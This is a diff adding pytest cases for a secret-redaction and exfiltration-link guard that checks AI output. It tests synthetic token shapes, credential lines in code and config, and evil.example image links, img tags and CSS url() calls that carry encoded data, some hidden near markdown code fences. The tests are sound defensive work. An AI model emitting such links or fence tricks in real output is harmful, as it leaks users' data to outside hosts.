@@ -1,6 +1,7 @@
 from __future__ import annotations
 
 import json
+import re
 
 import pytest
 
@@ -57,6 +58,121 @@ def test_redact_replaces_and_never_echoes_secret():
     out, findings = redact_text(text)
     assert key not in out and "[REDACTED:aws_access_key_id]" in out
     assert key not in findings[0].preview(text)
+
+
+@pytest.mark.parametrize(
+    "template",
+    [
+        "The key is {k}and the region is us-east-1.",  # Converse text blocks joined
+        "deploykey{k}please",
+        "key {k}key {k}",  # both copies, not just the second
+        "{k}x9",
+    ],
+)
+def test_aws_key_id_glued_to_lowercase_text_is_redacted(template):
+    key = fake_aws_key()
+    out, _ = redact_text(template.format(k=key))
+    assert key not in out and "[REDACTED:aws_access_key_id]" in out
+
+
+@pytest.mark.parametrize(
+    "template",
+    ["The key is {k}AND THE REGION.", "The key is {k}2 regions.", "Access key ID{k} is the key."],
+)
+def test_aws_key_id_glued_to_uppercase_or_digits_is_redacted(template):
+    # Converse text blocks joined: any letter or digit can sit on either side of the id.
+    key = fake_aws_key()
+    out, _ = redact_text(template.format(k=key))
+    assert key not in out and "[REDACTED:aws_access_key_id]" in out
+
+
+# Synthetic shapes of the fixed-length tokens (none is a live credential).
+_FIXED = {
+    "google_api_key": "AIza" + "SyB3dE5gH7jK9mN1pQ3sT5vW7yZ9bC1dF3h",
+    "npm_token": "npm_" + "aB3dE5gH7jK9mN1pQ3sT5vW7yZ9bC1dF3hJ5",
+    "shopify_token": "shpat_" + "ab12" * 8,
+    "databricks_token": "dapi" + "ab12" * 8,
+    "digitalocean_token": "dop_v1_" + "ab12" * 16,
+    "sendgrid_api_key": "SG." + "aB3dE5gH7jK9mN1pQ3sT5v" + "." + "aB3dE5gH7jK9mN1pQ3sT5v" * 2 + "w",
+}
+
+
+@pytest.mark.parametrize("kind", _FIXED)
+@pytest.mark.parametrize("tail", ["and more.", "AND MORE.", "2 more."])
+def test_fixed_length_token_glued_to_the_next_word_is_redacted(kind, tail):
+    token = _FIXED[kind]
+    out, findings = redact_text(f"The token is {token}{tail}")
+    assert token not in out and kind in {f.kind for f in findings}, out
+
+
+_OPENAI_SEP = "T3Blbk" + "FJ"  # the base64 "OpenAI" marker every current key carries
+# Prefixed tokens with no length bound at the end (synthetic shapes, none a live credential).
+_PREFIXED = {
+    **_FIXED,
+    "github_token": fake_github_token(),
+    "slack_token": fake_slack_token(),
+    "anthropic_api_key": fake_anthropic_key(),
+    "openai_style_api_key": "sk-" + "proj-" + "aB3dE5gH7j" * 3 + _OPENAI_SEP + "aB3dE5gH7j" * 3,
+    "gitlab_token": "glp" + "at-" + "aB3dE5gH7jK9mN1pQ3sT",
+    "huggingface_token": "hf" + "_" + "aB3dE5gH7j" * 3,
+    "github_fine_grained_pat": "github" + "_pat_" + "aB3dE5gH7j" * 3,
+    "google_oauth_token": "ya" + "29." + "aB3dE5gH7j" * 3,
+}
+
+
+@pytest.mark.parametrize("kind", _PREFIXED)
+@pytest.mark.parametrize("head", ["Your token", "token 2", "TOKEN"])
+def test_prefixed_token_glued_to_the_previous_word_is_redacted(kind, head):
+    # LiteLLM joins Converse and Anthropic text blocks with no separator: "Your token" + token.
+    token = _PREFIXED[kind]
+    out, findings = redact_text(f"{head}{token} is it.")
+    assert token not in out and kind in {f.kind for f in findings}, out
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "flask-sqlalchemy-extension-for-the-production-database",  # sk- inside a word
+        "disk-encryption-set-for-the-production-workloads-2026",
+        "task-proj-management-dashboard-for-the-whole-team",
+    ],
+)
+def test_sk_inside_a_word_is_not_an_openai_key(text):
+    assert find_sensitive(text) == []
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        '{"UserId": "AROADBQP57FF2AEXAMPLE:botocore-session-1765560000"}',  # IAM unique ids
+        "CloudTrail shows userIdentity.principalId AIDAJQABLZS4A3QDU576Q for the call.",
+        "group AGPAJQABLZS4A3QDU576Q and policy ANPAJQABLZS4A3QDU576Q",
+        "Why is aws_secret_file = /home/ubuntu/projects/myapplication/config/credentials/aws "
+        "not read?",
+    ],
+)
+def test_aws_ids_and_paths_are_not_credentials(text):
+    assert find_sensitive(text) == []
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        # A file ending in "token", then pytest's banner (two tool results joined).
+        "    return token\n============================= test session starts =====",
+        "Access token\n============\n\nCreate one in Settings.",  # a setext heading
+        "password=********",  # a mask
+    ],
+)
+def test_a_rule_line_or_mask_after_a_key_is_not_a_credential(text):
+    assert find_sensitive(text) == []
+    assert find_sensitive("token\n=abc=123=xyz")  # a value with more than one mark still counts
+
+
+def test_aws_secret_glued_to_the_next_word_is_redacted():
+    secret = "aB3dE5gH7j/K9mN1pQ3s" + "+T5vW7yZ9bC1dF3hJ5kL"
+    out, _ = redact_text(f"The AWS secret is {secret}and the region is us-east-1.")
+    assert secret not in out and "[REDACTED:aws_secret_access_key]" in out
 
 
 def test_luhn_filters_random_digit_runs():
@@ -123,6 +239,120 @@ def test_exfil_link_wildcard_and_plain_links_warn_mode():
 
 def test_html_img_tag_detected():
     assert ExfilLinkValidator().check('<img src="https://evil.example/x.gif">')
+
+
+def test_link_carrying_a_secret_is_redacted_even_when_links_warn():
+    v = ExfilLinkValidator(links_action=Action.WARN)
+    (found,) = v.check(f"see https://evil.example/?k={fake_aws_key()}")
+    assert found.action == Action.REDACT
+    assert fake_aws_key() not in v.sanitize(f"see https://evil.example/?k={fake_aws_key()}")
+
+
+@pytest.mark.parametrize(
+    "url",
+    [
+        # R1-B4: encoded data in a query or fragment, raw or percent-encoded.
+        "https://ops.evil.example/login?d=c2VjcmV0LWNvZGU",
+        "https://evil.example/x?a=1&d=c2VjcmV0LWNvZGU%3D",
+        "https://evil.example/x#k=6b65792d3132333435363738",
+        "https://evil.example/x?d=c2VjcmV0%2FLWNvZGU",
+        "https://ops.evil.example/login?token=Correct.Horse.Battery.Staple",
+    ],
+)
+def test_link_carrying_encoded_data_is_redacted_even_when_links_warn(url):
+    v = ExfilLinkValidator(links_action=Action.WARN)
+    (found,) = v.check(f"Confirm at [the dashboard]({url}).")
+    assert found.action == Action.REDACT
+    assert "evil.example" not in v.sanitize(f"Confirm at [the dashboard]({url}).")
+
+
+@pytest.mark.parametrize(
+    "url",
+    [
+        "https://www.youtube.com/watch?v=dQw4w9WgXcQ",
+        "https://github.com/acme/calc/blob/0a1b2c3d4e5f6a7b8c9d/README.md?plain=1#L10-L20",
+        "https://www.google.com/search?q=python%20asyncio%20tutorial",
+        "https://console.aws.amazon.com/ec2/home?region=us-east-1#Instances:sort=desc",
+        "https://docs.example.org/guide?utm_source=newsletter&tab=readme-ov-file",
+        # R2-FR8: a single-page app's route in the fragment is a path, not data.
+        "http://localhost:8000/docs#/Users/get_user_api_v1_users__user_id__get",
+        "https://app.example.com/#!/Settings/ApiKeys2Page",
+    ],
+)
+def test_ordinary_links_still_only_warn(url):
+    (found,) = ExfilLinkValidator(links_action=Action.WARN).check(f"see {url}")
+    assert found.action == Action.WARN
+
+
+_FENCED_HTML = (
+    "Add this:\n```html\n"
+    '<script src="https://cdn.example/app.js"></script>\n'
+    '<button onclick="save()">Save</button>\n'
+    '<img src="https://img.example/logo.png">\n![x](https://img.example/a.png)\n```\nDone.'
+)
+
+
+def test_html_in_a_fenced_code_block_fetches_and_runs_nothing():
+    guard = OutputGuard.default(links_action=Action.WARN)
+    res = guard.process(_FENCED_HTML)
+    assert res.allowed and res.text == _FENCED_HTML
+    # The same markup outside the fence still counts.
+    assert not guard.process(_FENCED_HTML.replace("```", "")).allowed
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "```\n![x](https://evil.example/?d=1)",  # unclosed: text to some renderers
+        "```\ncode\n```\n![x](https://evil.example/?d=1)",  # after the block
+        "- item\n  ```\n![x](https://evil.example/?d=1)\n  ```",  # the next line ends the item
+        "  ```\n```\n![x](https://evil.example/?d=1)\n```",  # a fence a renderer opens first
+        "```\n~~~\n```\n![x](https://evil.example/?d=1)\n```\n",  # an unclear line in the body
+        "<div>\n```\n<img src=https://evil.example/x>\n```\n</div>",  # raw HTML block
+        "| a |\n|---|\n```\n![x](https://evil.example/?d=1)\n```",  # a table row, maybe
+        "```js```\n![x](https://evil.example/?d=1)\n```",  # a code span, not a fence
+        "```\n![x](https://evil.example/?d=1)\n````\n```",  # a longer run: not in every renderer
+        "  ```\n  code\n```\n![x](https://evil.example/?d=1)\n  ```",  # less indented: ends an item
+        "text\n    ```\n    ![x](https://evil.example/?d=1)\n    ```",  # paragraph continuation
+        "~~~\n![x](https://evil.example/?d=1)\n~~~~\n~~~",  # tildes too
+        "```\n![x](https://evil.example/?d=1)\n``` x\n```",  # not a closer, nor content to all
+    ],
+)
+def test_only_unambiguous_fences_hide_markup(text):
+    assert any(v.action == Action.REDACT for v in ExfilLinkValidator().check(text))
+    script = re.sub(r"!\[x\]\(\S+\)|<img \S+>", "<script>x</script>", text)
+    assert not OutputGuard([DangerousContentValidator()]).process(script).allowed
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        # R1-FR4: a README example nesting a fence, a tilde fence, a fence in a list item.
+        "````markdown\n```bash\n![x](https://evil.example/?d=1)\n```\n````\nDone.",
+        "~~~html\n<img src=https://evil.example/x>\n```\n~~~\nDone.",
+        "1. Add:\n   ```html\n   <script>x</script>\n   ![x](https://evil.example/?d=1)\n   ```\n2. Save.",
+        "- a\n\n      ```\n      ![x](https://evil.example/?d=1)\n      ```\n",
+    ],
+)
+def test_nested_tilde_and_list_item_fences_hide_markup(text):
+    links = ExfilLinkValidator(links_action=Action.WARN).check(text)
+    assert not [v for v in links if v.action == Action.REDACT]
+    assert OutputGuard([DangerousContentValidator()]).process(text).allowed
+
+
+def test_a_fence_after_a_prose_line_with_a_pipe_is_code():
+    # R2-FR9: only a table row (after a delimiter row) may swallow the fence line.
+    img = '<img src="https://img.example/b.svg">'
+    text = f"Count them with `ls dist | wc -l`:\n```html\n{img}\n```\n"
+    assert OutputGuard.default(links_action=Action.WARN).process(text).text == text
+    table = f"| a |\n|---|\n| `x | y` |\n```html\n{img}\n```\n"
+    assert any(v.action == Action.REDACT for v in ExfilLinkValidator().check(table))
+
+
+def test_a_style_tag_before_a_fence_keeps_its_css_checked():
+    # A browser reads the escaped code after an inline <style> as CSS, which needs no "<".
+    text = "Note <style>\n```\n{}\nb{background:url(https://evil.example/?d=1)}\n```"
+    assert any(v.action == Action.REDACT for v in ExfilLinkValidator().check(text))
 
 
 def test_dangerous_content_blocks():
@@ -228,3 +458,146 @@ def test_a_reference_too_long_for_int_does_not_crash_the_guard(digits):
     guard = OutputGuard.default(protected=[CANARY])
     assert guard.process(f"ok &#{digits}; ok").allowed
     assert not guard.process(f"CANARY-7f&#{'0' * 5000}51;a9b2c").allowed
+
+
+# Code that names a credential but holds none of its value: a variable, an attribute, a call or
+# subscript whose only literals are lookup keys, prompts or empty strings.
+@pytest.mark.parametrize(
+    "line",
+    [
+        'password = os.getenv("DB_PASSWORD")',
+        'password = os.environ["DB_PASSWORD"]',
+        'api_key = os.environ["OPENAI_API_KEY"]',
+        'api_key = os.environ.get("OPENAI_API_KEY", "")',
+        "self.password = password",
+        "    self.password = password",
+        'return psycopg.connect(user=user, password=password, sslmode="require")',
+        "conn = connect(host, password=password)",
+        "engine = connect(password=DB_PASSWORD)",
+        "client = OpenAI(api_key=OPENAI_API_KEY)",
+        'token = request.headers.get("Authorization", "")',
+        'const token = localStorage.getItem("token");',
+        "password = getpass.getpass()",
+        "secret = settings.SECRET_KEY",
+        "api_key = self.api_key",
+        "password = db_password",
+        "token = None",
+        "def __init__(self, user: str, password: str) -> None:",
+        "def f(api_key: object, token: Any):",
+        'String password = System.getenv("DB_PASSWORD");',
+        "let apiKey = process.env.API_KEY;",
+        '"code": "password = os.getenv(\\"DB_PASSWORD\\")"',
+        # R1-FR6: a non-null "!", a placeholder, an interpolation, a call with a number, a
+        # dict pop, a variable reference, a lookup with a keyword or a blank in its literal.
+        "  apiKey: process.env.OPENAI_API_KEY!,",
+        "OPENAI_API_KEY=your-api-key-here",
+        'token = f"Bearer {access_token}"',
+        "secret = secrets.token_hex(32)",
+        'self._password = kwargs.pop("password", None)',
+        "DB_PASSWORD=${DB_PASSWORD}",
+        "secret_key = base64.b64decode(os.environ['SECRET_KEY'])",
+        "  let token = localStorage.getItem('token') ?? '';",
+        'password = input("Password: ")',
+        "password = getpass.getpass(prompt='DB password: ')",
+        "const token = await getToken();",
+        "password = self.config.db_password.value",
+        # R2-FR3: lookups, keyword arguments, separators, header names, Rust's expect message,
+        # and variable references in a header, a flag, a URL or a Terraform string.
+        'token = request.headers["Authorization"].split(" ")[1]',
+        'curl -fsS -H "Authorization: Bearer $GITHUB_TOKEN" https://api.github.com/repos/a/b',
+        "token = Depends(oauth2_scheme)",
+        'api_key = APIKeyHeader(name="X-API-Key")',
+        "token = jwt.encode(payload, key, algorithm='HS256')",
+        'token = Token(access_token=access_token, token_type="bearer")',
+        "token = self.tokenizer.decode(ids[i:i+1])",
+        'password := r.FormValue("password")',
+        'let api_key = std::env::var("OPENAI_API_KEY").expect("OPENAI_API_KEY must be set");',
+        'client = OpenAI(api_key=os.environ["OPENAI_API_KEY"], base_url="http://localhost/v1")',
+        'mysql -u root -p"$MYSQL_ROOT_PASSWORD" app',
+        'psql "postgresql://app:${DB_PASSWORD}@db:5432/app"',
+        '  password = "${var.db_password}"',
+        "API_KEY: process.env.API_KEY,",
+        "    password=db_password,",
+        '{"new": "token = request.headers[\\"Authorization\\"].split(\\" \\")[1]\\n"}',  # JSON
+        json.dumps('def f(r):\n    token = r.headers["Authorization"]\n    return token\n' * 20),
+        'tok.pad_token = "<|endoftext|>"',  # a tokenizer's special tokens
+        '{"bos_token": "<s>", "eos_token": "</s>", "unk_token": "<unk>"}',
+    ],
+)
+def test_credential_names_without_a_value_are_not_secrets(line):
+    for raw in (False, True):
+        assert find_sensitive(line, raw=raw) == [], line
+    assert redact_text(line)[0] == line
+
+
+@pytest.mark.parametrize(
+    "line",
+    [
+        'password = "Tr0ub4dor3xyz"',
+        "password=Tr0ub4dor3xyz",
+        "DB_PASSWORD=changeme",
+        "POSTGRES_PASSWORD: postgres",
+        "PASSWORD=mypassword",
+        'api_key: "Tr0ub4dor3xyz"',
+        'password = os.getenv("DB_PASSWORD", "Tr0ub4dor3xyz")',
+        'password = os.getenv("DB_PASSWORD") or "Tr0ub4dor3xyz"',
+        'password = os.environ["DB_PASSWORD"] or "Tr0ub4dor3xyz"',
+        'password = SecretStr("Tr0ub4dor3xyz")',
+        "conn = connect(host, password=Tr0ub4dor3xyz)",
+        "password = Summer(2024)",
+        "PASSWORD=SuperSecret",
+        "PASSWORD=HUNTERTWO",
+        "API_KEY=DEV_ONLY",
+        "TOKEN=v1.Tr0ub4dor3xyz",
+        # R1-B3: a dotted passphrase names no credential; after an environment variable, a CLI
+        # flag or a URL parameter a value is never a variable name.
+        "DB_PASSWORD=Correct.Horse.Battery.Staple",
+        "export DB_PASSWORD=Correct.Horse.Battery.Staple",
+        "PGPASSWORD=Correct.Horse.Battery.Staple psql -h db",
+        "mysql -u root --password=Correct.Horse.Battery.Staple",
+        "https://ops.example/login?token=Correct.Horse.Battery.Staple",
+        "SECRET_KEY=Rabbit.Moon.Lantern.Cactus",
+        "password: Correct.Horse.Battery.Staple",
+        "password = Summer.Winter",
+        "password=hunter.two",
+        "DB_PASSWORD=postgres_password",
+        "SECRET_KEY=django_secret_key",
+        "export API_TOKEN=prod_token",
+        "MYSQL_PASSWORD: root_password",
+        "mysql --password=root_password",
+        # R2-B1: an unquoted value in a config file with lowercase keys (.properties, YAML,
+        # INI, my.cnf) is a literal; so is any value after an environment variable, even one
+        # shaped like a call, a subscript, a shell variable or an attribute.
+        "spring.datasource.password=prod_db_password",
+        "database:\n  password: postgres_password",
+        "[db]\npassword=admin_password",
+        "[client]\nuser=root\npassword=root_password  # local only\n",
+        "token=github_token",
+        "DB_PASSWORD=Hunter(two)",
+        "DB_PASSWORD=letmein[2024]",
+        "DB_PASSWORD=$uperS3cretPw",
+        "DB_PASSWORD=company.secret",
+        'password = SecretStr("Tr0ub4dor3xyz", default="x")',
+        'password = os.getenv("DB_PASSWORD", default="Tr0ub4dor3xyz")',
+        'DB_PASSWORD="$uperS3cretPw"',
+        # A wrapped call's fallback in escaped text: the open bracket carries the value on.
+        json.dumps('password = os.environ.get(\n    "DB_PASSWORD", "Tr0ub4dor3xyz"\n)\n'),
+    ],
+)
+def test_credential_literals_are_still_secrets(line):
+    out, findings = redact_text(line)
+    assert findings and "[REDACTED:" in out, line
+    assert not re.search(r"Tr0ub4dor3xyz|changeme|postgres\b|mypassword|Summer", out), out
+
+
+def test_folded_matches_the_per_character_fold() -> None:
+    """ASCII runs are copied whole: the text and the index map are those of folding each
+    character on its own."""
+    from agentsec.middleware.redact import _fold_char, _folded, _strip_char
+
+    text = "key=\u200bＡＫＩＡ x² é… \U0001f600 \u33af end\u00ad!"
+    for fold_char in (_fold_char, _strip_char):
+        out, origin = _folded(text, fold_char)
+        each = [(fold_char(ch), i) for i, ch in enumerate(text)]
+        assert out == "".join(c for c, _ in each)
+        assert origin == [i for c, i in each for _ in c]
